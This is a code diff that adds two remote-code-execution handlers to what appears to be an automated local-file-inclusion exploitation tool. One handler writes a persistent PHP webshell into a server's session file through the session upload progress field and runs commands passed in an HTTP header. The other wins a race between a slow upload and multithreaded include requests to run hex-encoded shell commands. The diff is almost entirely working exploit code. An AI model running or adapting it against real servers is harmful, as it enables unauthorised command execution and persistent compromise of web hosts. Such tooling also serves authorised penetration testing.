@@ -7,11 +7,14 @@ import re
 import struct
 import string
 import random
+import socket
+import threading
 import time
 import base64
 import zlib
 from lib.techniques.base import combine_injection
 from lib.tamper import apply_tampers
+from lib.http_client import SSL_CONTEXT
 from lib.logger import random_string, ANSIColors
 
 
@@ -25,6 +28,8 @@ RCE_PRIORITY = [
     'data:// wrapper',
     'pearcmd (config-create)',
     'pearcmd (install)',
+    'session upload progress (no cleanup)',
+    'session upload progress race',
     'php://filter wrapper',
 ]
 
@@ -141,6 +146,12 @@ def _create_handler(config, http_client, finding, parts, inject_idx):
             config, http_client, finding, parts, inject_idx)
     elif tech.startswith('pearcmd'):
         return PearcmdHandler(
+            config, http_client, finding, parts, inject_idx)
+    elif tech == 'session upload progress (no cleanup)':
+        return SessionNoCleanupHandler(
+            config, http_client, finding, parts, inject_idx)
+    elif tech == 'session upload progress race':
+        return SessionRaceHandler(
             config, http_client, finding, parts, inject_idx)
     elif tech == 'php://filter wrapper':
         return PhpFilterHandler(
@@ -539,6 +550,286 @@ class PearcmdHandler(BaseRceHandler):
             self.logger.payload(test_case)
             return self.client.send_request(
                 url_override=url, post_override=test_case)
+
+
+# ======================================================================
+# Session upload progress handlers
+# ======================================================================
+
+class SessionNoCleanupHandler(BaseRceHandler):
+    """OS-shell via session upload progress when cleanup is Off.
+
+    When ``session.upload_progress.cleanup`` is Off, the PHP code
+    written to the session file persists after the upload finishes.
+    We write a webshell once and then include the session file for
+    every command.
+    """
+
+    UPLOAD_SIZE = 200000
+
+    def __init__(self, *args, **kwargs):
+        super().__init__(*args, **kwargs)
+        extra = self.finding.extra
+        self._save_path = extra.get('session_save_path', '/tmp')
+        self._progress_name = extra.get(
+            'progress_name', 'PHP_SESSION_UPLOAD_PROGRESS')
+        self._session_id = None
+        self._session_file = None
+
+    def setup(self):
+        self._session_id = 'bttealfi' + random_string()
+        self._session_file = (
+            f'{self._save_path}/sess_{self._session_id}')
+
+        php_code = (
+            f'<?php echo"{self.prefix_marker}";'
+            f'passthru($_SERVER["HTTP_X_C"]);'
+            f'echo"{self.suffix_marker}";?>')
+
+        if not self._upload_session(php_code):
+            return False
+
+        test_marker = random_string()
+        output = self.execute(f'echo {test_marker}')
+        if output and test_marker in output:
+            return True
+        return False
+
+    def execute(self, cmd):
+        if not self._session_file:
+            return None
+        resp = self._send_lfi(
+            self._session_file,
+            extra_headers={'X-C': cmd})
+        if resp == 'Q':
+            return 'Q'
+        if resp is None:
+            return None
+        return self._extract_output(resp.body)
+
+    def _upload_session(self, php_code):
+        cfg = self.config
+        target = cfg.target.parsed_url
+        boundary = f'BTteaLFI{random_string()}'
+        large_data = 'B' * self.UPLOAD_SIZE
+
+        body = (
+            f'--{boundary}\r\n'
+            f'Content-Disposition: form-data; '
+            f'name="{self._progress_name}"\r\n'
+            f'\r\n'
+            f'{php_code}\r\n'
+            f'--{boundary}\r\n'
+            f'Content-Disposition: form-data; name="file"; '
+            f'filename="upload.bin"\r\n'
+            f'Content-Type: application/octet-stream\r\n'
+            f'\r\n'
+            f'{large_data}\r\n'
+            f'--{boundary}--\r\n'
+        )
+        body_bytes = body.encode()
+
+        uri = target.uri
+        query = target.query.replace('*', '') if target.query else ''
+        if query:
+            uri += '?' + query
+
+        cookie_line = f'PHPSESSID={self._session_id}'
+        if cfg.target.cookie:
+            cookie_line = f'{cfg.target.cookie}; {cookie_line}'
+
+        req = (
+            f"POST {uri} HTTP/1.1\r\n"
+            f"Host: {target.netloc}\r\n"
+            f"Cookie: {cookie_line}\r\n"
+            f"Content-Type: multipart/form-data; "
+            f"boundary={boundary}\r\n"
+            f"Content-Length: {len(body_bytes)}\r\n"
+            f"Connection: close\r\n"
+            f"\r\n"
+        )
+
+        try:
+            conn = socket.create_connection(
+                (target.domain, target.port),
+                timeout=cfg.timeout)
+            if target.protocol == 'https':
+                conn = SSL_CONTEXT.wrap_socket(
+                    conn, server_hostname=target.domain)
+            try:
+                conn.sendall(req.encode() + body_bytes)
+                while conn.recv(4096):
+                    pass
+            finally:
+                conn.close()
+            return True
+        except (OSError, socket.timeout):
+            return False
+
+
+class SessionRaceHandler(BaseRceHandler):
+    """OS-shell via session upload progress race condition.
+
+    When ``session.upload_progress.cleanup`` is On (default), the
+    session data is removed after the upload finishes.  Every command
+    execution requires a new race: trickle-upload to keep the session
+    file alive while racing to include it via LFI.
+    """
+
+    UPLOAD_SIZE = 200000
+    CHUNK_SIZE = 512
+    CHUNK_DELAY = 0.005
+    LFI_THREADS = 15
+    MAX_RACE_ATTEMPTS = 50
+
+    def __init__(self, *args, **kwargs):
+        super().__init__(*args, **kwargs)
+        extra = self.finding.extra
+        self._save_path = extra.get('session_save_path', '/tmp')
+        self._progress_name = extra.get(
+            'progress_name', 'PHP_SESSION_UPLOAD_PROGRESS')
+        self._session_id = 'bttealfi' + random_string()
+        self._session_file = (
+            f'{self._save_path}/sess_{self._session_id}')
+
+    def setup(self):
+        test_marker = random_string()
+        output = self.execute(f'echo {test_marker}')
+        if output and test_marker in output:
+            return True
+        return False
+
+    def execute(self, cmd):
+        hex_cmd = cmd.encode().hex()
+        php_code = (
+            f'<?php echo"{self.prefix_marker}";'
+            f'passthru(hex2bin("{hex_cmd}"));'
+            f'echo"{self.suffix_marker}";?>')
+
+        for attempt in range(1, self.MAX_RACE_ATTEMPTS + 1):
+            result = self._race_once(php_code)
+            if result == 'Q':
+                return 'Q'
+            if result is not None:
+                return result
+
+        self.logger.debug(
+            f"session race failed after {self.MAX_RACE_ATTEMPTS} "
+            f"attempts for command: {cmd[:80]}")
+        return None
+
+    def _race_once(self, php_code):
+        cfg = self.config
+        target = cfg.target.parsed_url
+        boundary = f'BTteaLFI{random_string()}'
+        large_data = 'B' * self.UPLOAD_SIZE
+
+        body = (
+            f'--{boundary}\r\n'
+            f'Content-Disposition: form-data; '
+            f'name="{self._progress_name}"\r\n'
+            f'\r\n'
+            f'{php_code}\r\n'
+            f'--{boundary}\r\n'
+            f'Content-Disposition: form-data; name="file"; '
+            f'filename="upload.bin"\r\n'
+            f'Content-Type: application/octet-stream\r\n'
+            f'\r\n'
+            f'{large_data}\r\n'
+            f'--{boundary}--\r\n'
+        )
+        body_bytes = body.encode()
+
+        uri = target.uri
+        query = target.query.replace('*', '') if target.query else ''
+        if query:
+            uri += '?' + query
+
+        cookie_line = f'PHPSESSID={self._session_id}'
+        if cfg.target.cookie:
+            cookie_line = f'{cfg.target.cookie}; {cookie_line}'
+
+        header = (
+            f"POST {uri} HTTP/1.1\r\n"
+            f"Host: {target.netloc}\r\n"
+            f"Cookie: {cookie_line}\r\n"
+            f"Content-Type: multipart/form-data; "
+            f"boundary={boundary}\r\n"
+            f"Content-Length: {len(body_bytes)}\r\n"
+            f"Connection: close\r\n"
+            f"\r\n"
+        )
+        header_bytes = header.encode()
+
+        upload_started = threading.Event()
+        upload_done = threading.Event()
+
+        def upload_worker():
+            try:
+                conn = socket.create_connection(
+                    (target.domain, target.port),
+                    timeout=cfg.timeout + 10)
+                if target.protocol == 'https':
+                    conn = SSL_CONTEXT.wrap_socket(
+                        conn, server_hostname=target.domain)
+                try:
+                    conn.sendall(header_bytes)
+                    upload_started.set()
+                    for i in range(0, len(body_bytes),
+                                   self.CHUNK_SIZE):
+                        end = i + self.CHUNK_SIZE
+                        conn.sendall(body_bytes[i:end])
+                        time.sleep(self.CHUNK_DELAY)
+                    while True:
+                        chunk = conn.recv(4096)
+                        if not chunk:
+                            break
+                finally:
+                    conn.close()
+            except (OSError, socket.timeout):
+                upload_started.set()
+            finally:
+                upload_done.set()
+
+        t = threading.Thread(target=upload_worker, daemon=True)
+        t.start()
+        upload_started.wait(timeout=3)
+
+        result = self._parallel_include()
+        upload_done.wait(timeout=5)
+        return result
+
+    def _parallel_include(self):
+        found = threading.Event()
+        result_holder = [None]
+
+        def lfi_worker():
+            if found.is_set():
+                return
+            try:
+                resp = self._send_lfi(
+                    self._session_file, silent=True)
+                if resp == 'Q':
+                    return
+                if (resp and resp != ''
+                        and self.prefix_marker in resp.body):
+                    output = self._extract_output(resp.body)
+                    result_holder[0] = output
+                    found.set()
+            except Exception:
+                pass
+
+        threads = []
+        for _ in range(self.LFI_THREADS):
+            t = threading.Thread(target=lfi_worker, daemon=True)
+            t.start()
+            threads.append(t)
+        for t in threads:
+            t.join(timeout=self.config.timeout + 2)
+
+        if found.is_set():
+            return result_holder[0]
+        return None
 
 
 # ======================================================================
